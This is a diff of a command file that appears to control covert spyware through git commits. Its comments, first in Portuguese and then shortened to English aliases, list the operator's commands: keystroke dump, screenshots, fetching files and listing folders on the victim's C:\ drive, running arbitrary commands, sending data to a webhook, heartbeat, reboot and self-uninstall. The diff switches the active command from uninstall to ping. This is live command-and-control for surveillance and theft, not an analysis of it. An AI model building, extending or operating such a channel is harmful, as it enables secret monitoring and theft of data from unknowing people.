@@ -1,33 +1,9 @@
-# Escreve o comando em cmd= e faz commit. Para repetir, acrescenta ;2
+# cmd= to run | ;2 to repeat | log=1 capture | live=0 events only | hb=1 heartbeat
 #
-# teste | dados | enviar | foto | relatorio | suspender | reiniciar | actualizar | apagar
-# listar:C:\pasta
-# buscar:C:\ficheiro
-# correr:comando
-# webhook:https://...
-#
-# log=1 captura | live=0 so em eventos | hb=1 heartbeat
-# ============================================
-#  Escreve o comando na linha cmd= e faz commit.
-#  Para repetir o MESMO, acrescenta ;2 no fim.
-# ============================================
-#
-#  teste / ping ......... ver se responde
-#  dados / who .......... host, utilizador, IP, SO
-#  enviar / dump ........ manda o que ele escreveu
-#  foto / shot .......... captura de ecra
-#  listar:C:\Users ...... lista a pasta
-#  buscar:C:\a\f.pdf .... manda o ficheiro
-#  correr:whoami ........ executa um comando
-#  relatorio / shut ..... relatorio de sessao agora
-#  suspender / sleep .... suspende
-#  reiniciar / reboot ... reinicia
-#  actualizar / update .. actualiza-se
-#  apagar / uninstall ... remove tudo
-#
-# ============================================
+# ping who dump shot shut reboot sleep update uninstall
+# ls:C:\path   get:C:\file   sh:command   webhook:https://...
 
-cmd=apagar
+cmd=ping
 log=1
 live=0
 hb=1
